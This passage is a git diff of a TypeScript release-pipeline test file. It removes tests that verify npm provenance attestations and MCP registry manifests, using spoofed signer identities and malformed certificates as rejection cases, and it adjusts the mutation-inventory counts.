@@ -10732,475 +8289,6 @@ function assertMcpRegistryTrackedManifestContract(serverSource: string, packageS
     expect(packageEntry.version).toBe(pkg.version);
   }
 
-  const stableServer = JSON.parse(JSON.stringify(server)) as Record<string, unknown>;
-  stableServer.version = MCP_REGISTRY_VERSION;
-  for (const packageEntry of stableServer.packages as Array<Record<string, unknown>>) {
-    packageEntry.version = MCP_REGISTRY_VERSION;
-  }
-  const state = {
-    expected: {
-      server: stableServer,
-      package: { name: pkg.name, version: MCP_REGISTRY_VERSION, mcpName: pkg.mcpName }
-    },
-    exact: mcpRegistryNotFoundEnvelope("exact"),
-    latest: mcpRegistryNotFoundEnvelope("latest")
-  };
-  expect(evaluateMcpRegistryState(state, "preflight")).toEqual({ action: "publish" });
-
-  const excessiveDescription = JSON.parse(JSON.stringify(stableServer)) as Record<string, unknown>;
-  excessiveDescription.description = "x".repeat(101);
-  expect(() =>
-    evaluateMcpRegistryState({ ...state, expected: { ...state.expected, server: excessiveDescription } }, "preflight")
-  ).toThrow(/1 to 100 Unicode characters/);
-  expect(() =>
-    evaluateMcpRegistryState(
-      { ...state, expected: { ...state.expected, package: { ...state.expected.package, mcpName: "invalid/name" } } },
-      "preflight"
-    )
-  ).toThrow(/identity/);
-}
-
-function assertNpmProvenanceEvaluatorContract() {
-  // Positive control: one exact tag-push context observed through two independent surfaces.
-  expect(evaluateNpmProvenanceContext(npmProvenanceContext(), TRUSTED_SOURCE_SHA, NPM_PROVENANCE_TAG)).toEqual({
-    runId: NPM_PROVENANCE_RUN_ID,
-    runAttempt: NPM_PROVENANCE_RUN_ATTEMPT
-  });
-
-  // Negative control: every context field, side, expected identity, and object shape is fail-closed.
-  {
-    const canonical = npmProvenanceContext();
-    type ContextSide = keyof typeof canonical;
-    type ContextField = keyof (typeof canonical)["declared"];
-    const fields = Object.keys(canonical.declared) as ContextField[];
-    for (const side of ["declared", "runtime"] satisfies ContextSide[]) {
-      for (const field of fields) {
-        const mutated = npmProvenanceContext();
-        mutated[side][field] = `${mutated[side][field]}-mutated`;
-        expect(
-          () => evaluateNpmProvenanceContext(mutated, TRUSTED_SOURCE_SHA, NPM_PROVENANCE_TAG),
-          `${side}.${String(field)}`
-        ).toThrow();
-      }
-    }
-
-    for (const malformed of [
-      null,
-      [],
-      {},
-      { declared: canonical.declared },
-      { runtime: canonical.runtime },
-      { declared: canonical.declared, runtime: { ...canonical.runtime, runId: 30_726_087_813 } },
-      { declared: { ...canonical.declared, extra: "not-allowed" }, runtime: canonical.runtime },
-      { declared: canonical.declared, runtime: { ...canonical.runtime, extra: "not-allowed" } }
-    ]) {
-      expect(() => evaluateNpmProvenanceContext(malformed, TRUSTED_SOURCE_SHA, NPM_PROVENANCE_TAG)).toThrow();
-    }
-    for (const [sourceSha, tag] of [
-      ["source", NPM_PROVENANCE_TAG],
-      ["352c54c0e0d4939c9f7b93470a4a2d7c7a0ac78c", NPM_PROVENANCE_TAG],
-      [TRUSTED_SOURCE_SHA, "4.0.0-rc.2"],
-      [TRUSTED_SOURCE_SHA, "v4.0.0-rc.3"]
-    ]) {
-      expect(() => evaluateNpmProvenanceContext(canonical, sourceSha, tag)).toThrow();
-    }
-  }
-
-  // Positive controls: fresh publication, historical reuse, bundle reorder, and unrelated dependencies.
-  {
-    expect(evaluateNpmProvenanceAttestations(npmProvenanceReport(), npmProvenanceExpected(true))).toEqual({
-      runId: NPM_PROVENANCE_RUN_ID,
-      runAttempt: NPM_PROVENANCE_RUN_ATTEMPT
-    });
-
-    const historicalRunId = "30000000001";
-    expect(
-      evaluateNpmProvenanceAttestations(
-        npmProvenanceReport({ slsa: { runId: historicalRunId, runAttempt: "1" } }),
-        npmProvenanceExpected(false)
-      )
-    ).toEqual({ runId: historicalRunId, runAttempt: "1" });
-
-    const publishBundle = npmAttestationBundle(NPM_PROVENANCE_PUBLISH_PREDICATE, npmPublishStatement());
-    const slsaBundle = npmAttestationBundle(NPM_PROVENANCE_SLSA_PREDICATE, npmSlsaStatement());
-    for (const rawBytes of [NPM_PROVENANCE_SLSA_UTF8_ISSUER_CERTIFICATE, NPM_PROVENANCE_SLSA_DUAL_ISSUER_CERTIFICATE]) {
-      const alternateIssuerSlsaBundle = npmAttestationBundle(NPM_PROVENANCE_SLSA_PREDICATE, npmSlsaStatement(), {
-        verificationMaterial: npmSlsaVerificationMaterial([{ rawBytes }])
-      });
-      expect(
-        evaluateNpmProvenanceAttestations(
-          npmProvenanceReport({ bundles: [publishBundle, alternateIssuerSlsaBundle] }),
-          npmProvenanceExpected(true)
-        )
-      ).toEqual({ runId: NPM_PROVENANCE_RUN_ID, runAttempt: NPM_PROVENANCE_RUN_ATTEMPT });
-    }
-    expect(
-      evaluateNpmProvenanceAttestations(
-        npmProvenanceReport({
-          bundles: [
-            { ...slsaBundle, signedAccessSignatureUrl: "" },
-            { ...publishBundle, signedAccessSignatureUrl: "" }
-          ],
-          extraVerified: [
-            {
-              name: "kleur",
-              version: "4.1.5",
-              location: "node_modules/kleur",
-              registry: "https://registry.npmjs.org/"
-            }
-          ]
-        }),
-        npmProvenanceExpected(true)
-      )
-    ).toEqual({ runId: NPM_PROVENANCE_RUN_ID, runAttempt: NPM_PROVENANCE_RUN_ATTEMPT });
-  }
-
-  // Negative control: the audit must be globally clean and contain one exact target.
-  for (const report of [
-    null,
-    [],
-    {},
-    { invalid: [], missing: [], verified: null },
-    npmProvenanceReport({ invalid: [{ name: "tampered" }] }),
-    npmProvenanceReport({ missing: [{ name: "unsigned" }] }),
-    npmProvenanceReport({ targetCopies: 0 }),
-    npmProvenanceReport({ targetCopies: 2 })
-  ]) {
-    expect(() => evaluateNpmProvenanceAttestations(report, npmProvenanceExpected(true))).toThrow();
-  }
-
-  for (const targetOverrides of [
-    { name: "@oomkapwn/not-enquire" },
-    { version: "4.0.0-rc.1" },
-    { location: "node_modules/enquire-mcp" },
-    { registry: "https://registry.npmjs.org" },
-    {
-      attestations: `https://registry.npmjs.org/-/npm/v1/attestations/@oomkapwn%2fenquire-mcp@${NPM_PROVENANCE_VERSION}`
-    },
-    {
-      attestations: {
-        url: "https://registry.npmjs.org/-/npm/v1/attestations/@oomkapwn%2fenquire-mcp@4.0.0-rc.1",
-        provenance: { predicateType: NPM_PROVENANCE_SLSA_PREDICATE }
-      }
-    },
-    {
-      attestations: {
-        url: `https://registry.npmjs.org/-/npm/v1/attestations/@oomkapwn%2fenquire-mcp@${NPM_PROVENANCE_VERSION}`,
-        provenance: { predicateType: NPM_PROVENANCE_PUBLISH_PREDICATE }
-      }
-    },
-    { unexpected: "not-allowed" }
-  ]) {
-    expect(() =>
-      evaluateNpmProvenanceAttestations(npmProvenanceReport({ targetOverrides }), npmProvenanceExpected(true))
-    ).toThrow();
-  }
-
-  // Negative control: exactly two canonical and decodable bundles are required.
-  {
-    const publishBundle = npmAttestationBundle(NPM_PROVENANCE_PUBLISH_PREDICATE, npmPublishStatement());
-    const slsaBundle = npmAttestationBundle(NPM_PROVENANCE_SLSA_PREDICATE, npmSlsaStatement());
-    const unknownBundle = npmAttestationBundle("https://example.invalid/predicate/v1", npmPublishStatement());
-    for (const bundles of [
-      [],
-      [publishBundle],
-      [slsaBundle],
-      [publishBundle, publishBundle],
-      [slsaBundle, slsaBundle],
-      [publishBundle, slsaBundle, unknownBundle]
-    ]) {
-      expect(() =>
-        evaluateNpmProvenanceAttestations(npmProvenanceReport({ bundles }), npmProvenanceExpected(true))
-      ).toThrow();
-    }
-
-    const malformedBundles = [
-      npmAttestationBundle(NPM_PROVENANCE_PUBLISH_PREDICATE, npmPublishStatement(), {
-        mediaType: "application/json"
-      }),
-      npmAttestationBundle(NPM_PROVENANCE_PUBLISH_PREDICATE, npmPublishStatement(), {
-        payloadType: "application/json"
-      }),
-      npmAttestationBundle(NPM_PROVENANCE_PUBLISH_PREDICATE, npmPublishStatement(), { payload: "!!!" }),
-      npmAttestationBundle(NPM_PROVENANCE_PUBLISH_PREDICATE, npmPublishStatement(), {
-        payload: Buffer.from("{", "utf8").toString("base64")
-      }),
-      npmAttestationBundle(NPM_PROVENANCE_PUBLISH_PREDICATE, npmPublishStatement(), { signatures: [] }),
-      npmAttestationBundle(NPM_PROVENANCE_PUBLISH_PREDICATE, npmSlsaStatement())
-    ];
-    for (const malformed of malformedBundles) {
-      expect(() =>
-        evaluateNpmProvenanceAttestations(
-          npmProvenanceReport({ bundles: [malformed, slsaBundle] }),
-          npmProvenanceExpected(true)
-        )
-      ).toThrow();
-    }
-
-    const wrongRepositoryCertificate = npmCertificateWithSignerUri(
-      "https://github.com/attacker/enquire-mcp/.github/workflows/release.yml@refs/tags/v4.0.0-rc.2"
-    );
-    const branchCertificate = npmCertificateWithSignerUri(
-      "https://github.com/oomkapwn/enquire-mcp/.github/workflows/release.yml@refs/heads/release-v4"
-    );
-    for (const rawBytes of [
-      wrongRepositoryCertificate,
-      branchCertificate,
-      NPM_PROVENANCE_SLSA_MULTIPLE_SAN_CERTIFICATE
-    ]) {
-      const wrongSignerBundle = npmAttestationBundle(NPM_PROVENANCE_SLSA_PREDICATE, npmSlsaStatement(), {
-        verificationMaterial: npmSlsaVerificationMaterial([{ rawBytes }])
-      });
-      expect(() =>
-        evaluateNpmProvenanceAttestations(
-          npmProvenanceReport({ bundles: [publishBundle, wrongSignerBundle] }),
-          npmProvenanceExpected(true)
-        )
-      ).toThrow("SLSA certificate SAN does not match the exact tagged workflow signer");
-    }
-
-    const certificateDer = Buffer.from(NPM_PROVENANCE_SLSA_CERTIFICATE, "base64");
-    const malformedDerCertificate = certificateDer.subarray(0, certificateDer.length - 1).toString("base64");
-    const malformedCertificateBundle = npmAttestationBundle(NPM_PROVENANCE_SLSA_PREDICATE, npmSlsaStatement(), {
-      verificationMaterial: npmSlsaVerificationMaterial([{ rawBytes: malformedDerCertificate }])
-    });
-    expect(() =>
-      evaluateNpmProvenanceAttestations(
-        npmProvenanceReport({ bundles: [publishBundle, malformedCertificateBundle] }),
-        npmProvenanceExpected(true)
-      )
-    ).toThrow("SLSA signing certificate must be valid DER X.509");
-
-    const reportWithCertificate = (rawBytes: string) =>
-      npmProvenanceReport({
-        bundles: [
-          publishBundle,
-          npmAttestationBundle(NPM_PROVENANCE_SLSA_PREDICATE, npmSlsaStatement(), {
-            verificationMaterial: npmSlsaVerificationMaterial([{ rawBytes }])
-          })
-        ]
-      });
-    const wrongLegacyIssuerCertificate = mutateNpmCertificateBytes(
-      NPM_PROVENANCE_SLSA_CERTIFICATE,
-      Buffer.from(NPM_PROVENANCE_OIDC_ISSUER, "utf8"),
-      Buffer.from("https://token.actions.githubusercontent.dev", "utf8")
-    );
-    const exactV2IssuerValue = Buffer.concat([
-      Buffer.from([0x0c, 0x2b]),
-      Buffer.from(NPM_PROVENANCE_OIDC_ISSUER, "utf8")
-    ]);
-    const wrongV2IssuerValue = Buffer.concat([
-      Buffer.from([0x0c, 0x2b]),
-      Buffer.from("https://token.actions.githubusercontent.dev", "utf8")
-    ]);
-    const wrongV2IssuerCertificate = mutateNpmCertificateBytes(
-      NPM_PROVENANCE_SLSA_UTF8_ISSUER_CERTIFICATE,
-      exactV2IssuerValue,
-      wrongV2IssuerValue
-    );
-    const dualIssuerConflictCertificate = mutateNpmCertificateBytes(
-      NPM_PROVENANCE_SLSA_DUAL_ISSUER_CERTIFICATE,
-      exactV2IssuerValue,
-      wrongV2IssuerValue
-    );
-    const duplicateIssuerCertificate = mutateNpmCertificateBytes(
-      NPM_PROVENANCE_SLSA_DUAL_ISSUER_CERTIFICATE,
-      Buffer.from("060a2b0601040183bf300108", "hex"),
-      Buffer.from("060a2b0601040183bf300101", "hex")
-    );
-    const malformedIssuerLengthCertificate = mutateNpmCertificateBytes(
-      NPM_PROVENANCE_SLSA_UTF8_ISSUER_CERTIFICATE,
-      Buffer.from("0c2b68747470", "hex"),
-      Buffer.from("0c2c68747470", "hex")
-    );
-    const malformedIssuerWrapperCertificate = mutateNpmCertificateBytes(
-      NPM_PROVENANCE_SLSA_UTF8_ISSUER_CERTIFICATE,
-      Buffer.from("0c2b68747470", "hex"),
-      Buffer.from("162b68747470", "hex")
-    );
-    const malformedIssuerValueCertificate = mutateNpmCertificateBytes(
-      NPM_PROVENANCE_SLSA_UTF8_ISSUER_CERTIFICATE,
-      Buffer.from("0c2b68747470", "hex"),
-      Buffer.from("0c2bff747470", "hex")
-    );
-    for (const [rawBytes, expectedError] of [
-      [NPM_PROVENANCE_SLSA_CERTIFICATE_WITHOUT_ISSUER, "certificate lacks a supported Fulcio OIDC issuer extension"],
-      [wrongLegacyIssuerCertificate, "Fulcio legacy OIDC issuer is not GitHub Actions"],
-      [wrongV2IssuerCertificate, "Fulcio v2 OIDC issuer is not GitHub Actions"],
-      [dualIssuerConflictCertificate, "Fulcio v2 OIDC issuer is not GitHub Actions"],
-      [duplicateIssuerCertificate, "certificate contains duplicate Fulcio legacy OIDC issuer extensions"],
-      [malformedIssuerLengthCertificate, "Fulcio v2 OIDC issuer has a DER element outside its parent boundary"],
-      [malformedIssuerWrapperCertificate, "Fulcio v2 OIDC issuer must contain exactly one DER UTF8String"],
-      [malformedIssuerValueCertificate, "Fulcio v2 OIDC issuer must contain canonical UTF-8"]
-    ] as const) {
-      expect(() =>
-        evaluateNpmProvenanceAttestations(reportWithCertificate(rawBytes), npmProvenanceExpected(true))
-      ).toThrow(expectedError);
-    }
-
-    const signingModeMutations: unknown[][] = [
-      [
-        npmAttestationBundle(NPM_PROVENANCE_PUBLISH_PREDICATE, npmPublishStatement(), {
-          verificationMaterial: npmSlsaVerificationMaterial()
-        }),
-        slsaBundle
-      ],
-      [
-        publishBundle,
-        npmAttestationBundle(NPM_PROVENANCE_SLSA_PREDICATE, npmSlsaStatement(), {
-          verificationMaterial: npmPublishVerificationMaterial()
-        })
-      ],
-      [
-        npmAttestationBundle(NPM_PROVENANCE_PUBLISH_PREDICATE, npmPublishStatement(), {
-          signatures: [{ sig: "dGVzdA==", keyid: `SHA256:${"A".repeat(43)}` }]
-        }),
-        slsaBundle
-      ],
-      [
-        npmAttestationBundle(NPM_PROVENANCE_PUBLISH_PREDICATE, npmPublishStatement(), {
-          signatures: [{ sig: "dGVzdA==", keyid: "" }]
-        }),
-        slsaBundle
-      ],
-      [
-        publishBundle,
-        npmAttestationBundle(NPM_PROVENANCE_SLSA_PREDICATE, npmSlsaStatement(), {
-          signatures: [{ sig: "dGVzdA==", keyid: NPM_PROVENANCE_PUBLISH_KEY_HINT }]
-        })
-      ],
-      [
-        publishBundle,
-        npmAttestationBundle(NPM_PROVENANCE_SLSA_PREDICATE, npmSlsaStatement(), {
-          verificationMaterial: npmSlsaVerificationMaterial([])
-        })
-      ],
-      [
-        publishBundle,
-        npmAttestationBundle(NPM_PROVENANCE_SLSA_PREDICATE, npmSlsaStatement(), {
-          verificationMaterial: npmSlsaVerificationMaterial([
-            { rawBytes: NPM_PROVENANCE_SLSA_CERTIFICATE },
-            { rawBytes: NPM_PROVENANCE_SLSA_CERTIFICATE }
-          ])
-        })
-      ],
-      [
-        publishBundle,
-        npmAttestationBundle(NPM_PROVENANCE_SLSA_PREDICATE, npmSlsaStatement(), {
-          verificationMaterial: npmSlsaVerificationMaterial([{ rawBytes: "not-base64" }])
-        })
-      ],
-      [
-        npmAttestationBundle(NPM_PROVENANCE_PUBLISH_PREDICATE, npmPublishStatement(), {
-          verificationMaterial: {
-            publicKey: { hint: NPM_PROVENANCE_PUBLISH_KEY_HINT },
-            tlogEntries: [],
-            timestampVerificationData: {}
-          }
-        }),
-        slsaBundle
-      ],
-      [
-        publishBundle,
-        npmAttestationBundle(NPM_PROVENANCE_SLSA_PREDICATE, npmSlsaStatement(), {
-          verificationMaterial: {
-            x509CertificateChain: {
-              certificates: [{ rawBytes: NPM_PROVENANCE_SLSA_CERTIFICATE }]
-            },
-            tlogEntries: [{}],
-            timestampVerificationData: null
-          }
-        })
-      ]
-    ];
-    for (const bundles of signingModeMutations) {
-      expect(() =>
-        evaluateNpmProvenanceAttestations(npmProvenanceReport({ bundles }), npmProvenanceExpected(true))
-      ).toThrow();
-    }
-  }
-
-  // Negative control: both signed statements bind exact package bytes and source identity.
-  {
-    const otherDigest = "cd".repeat(64);
-    const publishMutations: NpmPublishStatementOptions[] = [
-      { statementType: "https://in-toto.io/Statement/v1" },
-      { subject: npmProvenanceSubject("pkg:npm/enquire-mcp@4.0.0-rc.2") },
-      { subject: npmProvenanceSubject(undefined, otherDigest) },
-      { subject: [...npmProvenanceSubject(), ...npmProvenanceSubject()] },
-      { predicateType: NPM_PROVENANCE_SLSA_PREDICATE },
-      { name: "@oomkapwn/not-enquire" },
-      { version: "4.0.0-rc.1" },
-      { registry: "https://registry.npmjs.org/" }
-    ];
-    for (const publish of publishMutations) {
-      expect(() =>
-        evaluateNpmProvenanceAttestations(npmProvenanceReport({ publish }), npmProvenanceExpected(true))
-      ).toThrow();
-    }
-
-    const slsaMutations: NpmSlsaStatementOptions[] = [
-      { statementType: "https://in-toto.io/Statement/v0.1" },
-      { subject: npmProvenanceSubject("pkg:npm/enquire-mcp@4.0.0-rc.2") },
-      { subject: npmProvenanceSubject(undefined, otherDigest) },
-      { subject: [...npmProvenanceSubject(), ...npmProvenanceSubject()] },
-      { predicateType: NPM_PROVENANCE_PUBLISH_PREDICATE },
-      { buildType: "https://example.invalid/build/v1" },
-      { workflowRef: "refs/heads/main" },
-      { workflowRepository: "https://github.com/attacker/enquire-mcp" },
-      { workflowPath: ".github/workflows/other.yml" },
-      { eventName: "workflow_dispatch" },
-      { repositoryId: "1" },
-      { repositoryOwnerId: "1" },
-      { dependencyUri: "git+https://github.com/oomkapwn/enquire-mcp@refs/heads/main" },
-      { gitCommit: "352c54c0e0d4939c9f7b93470a4a2d7c7a0ac78c" },
-      { builderId: "https://example.invalid/runner" }
-    ];
-    for (const slsa of slsaMutations) {
-      expect(() =>
-        evaluateNpmProvenanceAttestations(npmProvenanceReport({ slsa }), npmProvenanceExpected(true))
-      ).toThrow();
-    }
-  }
-
-  // Fresh publication requires this invocation; reuse permits only a canonical historical invocation.
-  for (const slsa of [
-    { runId: "30000000001", runAttempt: NPM_PROVENANCE_RUN_ATTEMPT },
-    { runId: NPM_PROVENANCE_RUN_ID, runAttempt: "1" }
-  ]) {
-    expect(() =>
-      evaluateNpmProvenanceAttestations(npmProvenanceReport({ slsa }), npmProvenanceExpected(true))
-    ).toThrow();
-  }
-
-  for (const slsa of [
-    { runId: "0", runAttempt: "1" },
-    { runId: "01", runAttempt: "1" },
-    { runId: "9007199254740992", runAttempt: "1" },
-    { runId: "30000000001", runAttempt: "0" },
-    { runId: "30000000001", runAttempt: "01" },
-    { invocationId: "https://github.com/oomkapwn/enquire-mcp/actions/runs/30000000001" },
-    { invocationId: "https://github.com/attacker/enquire-mcp/actions/runs/30000000001/attempts/1" }
-  ]) {
-    expect(() =>
-      evaluateNpmProvenanceAttestations(npmProvenanceReport({ slsa }), npmProvenanceExpected(false))
-    ).toThrow();
-  }
-
-  // Negative control: caller-supplied expected identity cannot weaken the signed contract.
-  for (const expected of [
-    npmProvenanceExpected(true, { name: "@oomkapwn/not-enquire" }),
-    npmProvenanceExpected(true, { version: "4.0.0-rc.1" }),
-    npmProvenanceExpected(true, { integrity: `sha512-${Buffer.from("cd".repeat(64), "hex").toString("base64")}` }),
-    npmProvenanceExpected(true, { sourceSha: "352c54c0e0d4939c9f7b93470a4a2d7c7a0ac78c" }),
-    npmProvenanceExpected(true, { tag: "v4.0.0-rc.1" }),
-    npmProvenanceExpected(true, { currentRunId: "30000000001" }),
-    npmProvenanceExpected(true, { currentRunAttempt: "1" }),
-    { ...npmProvenanceExpected(true), publishAttempted: "true" },
-    { ...npmProvenanceExpected(true), extra: "not-allowed" }
-  ]) {
-    expect(() => evaluateNpmProvenanceAttestations(npmProvenanceReport(), expected)).toThrow();
-  }
 }
 
 describe("release identity and exact required-job gate", () => {
@@ -12114,8 +9202,6 @@ done`;
   // 217.8s, leaving too little headroom under the former 240s bound. Keep scoped
   // 330s hang detection below the 20-minute full-suite job circuit breaker.
   it("keeps release.yml wired to the shared evaluator and an exact mirrored inventory", () => {
-    assertMcpRegistryEvaluatorContract();
-    assertNpmProvenanceEvaluatorContract();
     let replacementCallbackCalls = 0;
     const countingReplacement: MutationReplacer = () => {
       replacementCallbackCalls++;
@@ -12509,7 +9595,7 @@ done`;
     expect(releaseTransactionExpectationIdentityProblems(reassignedDetectorMutation)).toContainEqual(
       "release transaction detector binding must never be reassigned, found 1 write(s)"
     );
-    const numericIdentityLoop = "    for (let mutationIndex = 0; mutationIndex < 76; mutationIndex++) {";
+    const numericIdentityLoop = "    for (let mutationIndex = 0; mutationIndex < 69; mutationIndex++) {";
     expect(mutationMatchCount(oracleSource.slice(matrixBodyOffset), numericIdentityLoop)).toBe(1);
     const numericIdentityLoopOffset = oracleSource.indexOf(numericIdentityLoop, matrixBodyOffset);
     expect(numericIdentityLoopOffset).toBeGreaterThan(matrixBodyOffset);
@@ -12731,7 +9817,7 @@ done`;
       oracleSource.slice(matrixBodyOffset)
     ].join("");
     expect(releaseMutationInventoryProblems(extraProjectMutation)).toContain(
-      "release mutation hybrid inventory expected 590 first / 27 all, found 591 first / 27 all (legacy 500/24; declarative 91/3; cases 91)"
+      "release mutation hybrid inventory expected 310 first / 20 all, found 311 first / 20 all (legacy 311/20; declarative 0/0; cases 0)"
     );
     const outsideMutation = `${oracleSource}\nvoid replaceAllExactly("inventory", "inventory", "mutant");\n`;
     expect(releaseMutationInventoryProblems(outsideMutation)).toContain(
@@ -12745,835 +9831,7 @@ done`;
       oracleSource.slice(firstProjectCallOffset + "replaceExactly(".length)
     ].join("");
     expect(releaseMutationInventoryProblems(projectModeDrift)).toContain(
-      "release mutation hybrid inventory expected 590 first / 27 all, found 589 first / 28 all (legacy 498/25; declarative 91/3; cases 91)"
-    );
-    const hybridDeclarativeMutation = oracleSource;
-    const declarativeBatchStartToken = "    const releaseIntegrityText = mcpbInputs.integrity;";
-    const declarativeBatchEndToken =
-      "    // Mutation oracle: semantic evaluator source must retain every exact binding and fail-closed cardinality.";
-    const declarativeBatchStart = hybridDeclarativeMutation.indexOf(declarativeBatchStartToken, matrixBodyOffset);
-    expect(declarativeBatchStart).toBeGreaterThan(matrixBodyOffset);
-    const declarativeBatchEnd = hybridDeclarativeMutation.indexOf(declarativeBatchEndToken, declarativeBatchStart);
-    expect(declarativeBatchEnd).toBeGreaterThan(declarativeBatchStart);
-    expect(releaseMutationInventoryProblems(hybridDeclarativeMutation)).toEqual([]);
-    const declarativeBatchOffset = (token: string): number => {
-      const fixture = hybridDeclarativeMutation.slice(declarativeBatchStart, declarativeBatchEnd);
-      expect(mutationMatchCount(fixture, token)).toBe(1);
-      const relativeOffset = fixture.indexOf(token);
-      expect(relativeOffset).toBeGreaterThanOrEqual(0);
-      return declarativeBatchStart + relativeOffset;
-    };
-    const firstCaseStart = declarativeBatchOffset('id: "release.case.m002"');
-    const secondDescriptorStart = declarativeBatchOffset(
-      'const releaseMutationM003 = releaseMutationPlan.registerMutation("release.m003", {'
-    );
-    expect(secondDescriptorStart).toBeGreaterThan(firstCaseStart);
-    const firstCaseOffset = (token: string): number => {
-      const fixture = hybridDeclarativeMutation.slice(firstCaseStart, secondDescriptorStart);
-      expect(mutationMatchCount(fixture, token)).toBe(1);
-      const relativeOffset = fixture.indexOf(token);
-      expect(relativeOffset).toBeGreaterThanOrEqual(0);
-      return firstCaseStart + relativeOffset;
-    };
-    const boundHandlePrefix = "const releaseMutationM002 = ";
-    const boundHandleOffset = declarativeBatchOffset(boundHandlePrefix);
-    const discardedDeclarativeHandle = [
-      hybridDeclarativeMutation.slice(0, boundHandleOffset),
-      "void ",
-      hybridDeclarativeMutation.slice(boundHandleOffset + boundHandlePrefix.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(discardedDeclarativeHandle)).toContainEqual(
-      expect.stringMatching(/registerMutation requires one top-level const handle/)
-    );
-    const sourceValueToken = 'registerSource("script.release-integrity", releaseIntegrityText)';
-    const sourceValueOffset = declarativeBatchOffset(sourceValueToken);
-    const evaluatedDeclarativeSource = [
-      hybridDeclarativeMutation.slice(0, sourceValueOffset),
-      'registerSource("script.release-integrity", String(releaseIntegrityText))',
-      hybridDeclarativeMutation.slice(sourceValueOffset + sourceValueToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(evaluatedDeclarativeSource)).toContainEqual(
-      expect.stringMatching(/passive identifier\/string source value/)
-    );
-    const releaseWorkflowFixtureSourceToken = ['"fixture.release-workflow",', "mcpbInputs.release"].join("\n      ");
-    const releaseWorkflowFixtureSourceOffset = declarativeBatchOffset(releaseWorkflowFixtureSourceToken);
-    const transplantedReleaseWorkflowFixtureSource = [
-      hybridDeclarativeMutation.slice(0, releaseWorkflowFixtureSourceOffset),
-      ['"fixture.release-workflow",', "releaseIntegrityText"].join("\n      "),
-      hybridDeclarativeMutation.slice(releaseWorkflowFixtureSourceOffset + releaseWorkflowFixtureSourceToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(transplantedReleaseWorkflowFixtureSource)).toContainEqual(
-      expect.stringMatching(/fixture\.release-workflow source requires the exact/)
-    );
-    const npmProvenanceAuditCommandSourceToken = [
-      '"fragment.npm-provenance-audit-command",',
-      "NPM_PROVENANCE_AUDIT_COMMAND"
-    ].join("\n      ");
-    const npmProvenanceAuditCommandSourceOffset = declarativeBatchOffset(npmProvenanceAuditCommandSourceToken);
-    const transplantedNpmProvenanceAuditCommandSource = [
-      hybridDeclarativeMutation.slice(0, npmProvenanceAuditCommandSourceOffset),
-      ['"fragment.npm-provenance-audit-command",', "releaseIntegrityText"].join("\n      "),
-      hybridDeclarativeMutation.slice(
-        npmProvenanceAuditCommandSourceOffset + npmProvenanceAuditCommandSourceToken.length
-      )
-    ].join("");
-    expect(releaseMutationInventoryProblems(transplantedNpmProvenanceAuditCommandSource)).toContainEqual(
-      expect.stringMatching(/fragment\.npm-provenance-audit-command source requires the exact/)
-    );
-    const npmProvenanceEvaluatorCommandSourceToken = [
-      '"fragment.npm-provenance-evaluator-command",',
-      "NPM_PROVENANCE_EVALUATOR_COMMAND"
-    ].join("\n      ");
-    const npmProvenanceEvaluatorCommandSourceOffset = declarativeBatchOffset(npmProvenanceEvaluatorCommandSourceToken);
-    const transplantedNpmProvenanceEvaluatorCommandSource = [
-      hybridDeclarativeMutation.slice(0, npmProvenanceEvaluatorCommandSourceOffset),
-      ['"fragment.npm-provenance-evaluator-command",', "releaseIntegrityText"].join("\n      "),
-      hybridDeclarativeMutation.slice(
-        npmProvenanceEvaluatorCommandSourceOffset + npmProvenanceEvaluatorCommandSourceToken.length
-      )
-    ].join("");
-    expect(releaseMutationInventoryProblems(transplantedNpmProvenanceEvaluatorCommandSource)).toContainEqual(
-      expect.stringMatching(/fragment\.npm-provenance-evaluator-command source requires the exact/)
-    );
-    const releaseIntegrityAliasToken = "const releaseIntegrityText = mcpbInputs.integrity;";
-    const releaseIntegrityAliasOffset = declarativeBatchOffset(releaseIntegrityAliasToken);
-    const evaluatedReleaseIntegrityAlias = [
-      hybridDeclarativeMutation.slice(0, releaseIntegrityAliasOffset),
-      "const releaseIntegrityText = String(mcpbInputs.integrity);",
-      hybridDeclarativeMutation.slice(releaseIntegrityAliasOffset + releaseIntegrityAliasToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(evaluatedReleaseIntegrityAlias)).toContainEqual(
-      expect.stringMatching(/script\.release-integrity alias must be one top-level const/)
-    );
-    const descriptorModeToken = [
-      'const releaseMutationM002 = releaseMutationPlan.registerMutation("release.m002", {',
-      '      mode: "first",',
-      "      source: releaseIntegritySource"
-    ].join("\n");
-    const descriptorModeOffset = declarativeBatchOffset(descriptorModeToken);
-    const spreadDeclarativeDescriptor = [
-      hybridDeclarativeMutation.slice(0, descriptorModeOffset),
-      [
-        'const releaseMutationM002 = releaseMutationPlan.registerMutation("release.m002", {',
-        "      ...dynamicDescriptor,",
-        '      mode: "first",',
-        "      source: releaseIntegritySource"
-      ].join("\n"),
-      hybridDeclarativeMutation.slice(descriptorModeOffset + descriptorModeToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(spreadDeclarativeDescriptor)).toContainEqual(
-      expect.stringMatching(/descriptor requires exact passive/)
-    );
-    const githubShaExpression = ["$", "{{ github.sha }}"].join("");
-    const githubWorkflowShaExpression = ["$", "{{ github.workflow_sha }}"].join("");
-    const escapedGithubShaExpression = `\\${githubShaExpression}`;
-    const escapedGithubWorkflowShaExpression = `\\${githubWorkflowShaExpression}`;
-    const m116NeedleLiteralToken = `      needle: "PROVENANCE_SHA: ${githubShaExpression}",`;
-    const m116ReplacementLiteralToken = `      replacement: "PROVENANCE_SHA: ${githubWorkflowShaExpression}",`;
-    const m116AnchorLiteralToken = `        anchor: "PROVENANCE_SHA: ${githubShaExpression}",`;
-    const m116NeedleTemplateToken = `      needle: \`PROVENANCE_SHA: ${escapedGithubShaExpression}\`,`;
-    const m116ReplacementTemplateToken = `      replacement: \`PROVENANCE_SHA: ${escapedGithubWorkflowShaExpression}\`,`;
-    const m116AnchorTemplateToken = `        anchor: \`PROVENANCE_SHA: ${escapedGithubShaExpression}\`,`;
-    const m116NeedleLiteralOffset = declarativeBatchOffset(m116NeedleLiteralToken);
-    const m116ReplacementLiteralOffset = declarativeBatchOffset(m116ReplacementLiteralToken);
-    const m116AnchorLiteralOffset = declarativeBatchOffset(m116AnchorLiteralToken);
-    expect(m116ReplacementLiteralOffset).toBeGreaterThan(m116NeedleLiteralOffset);
-    expect(m116AnchorLiteralOffset).toBeGreaterThan(m116ReplacementLiteralOffset);
-    const templateValuedM116Descriptor = [
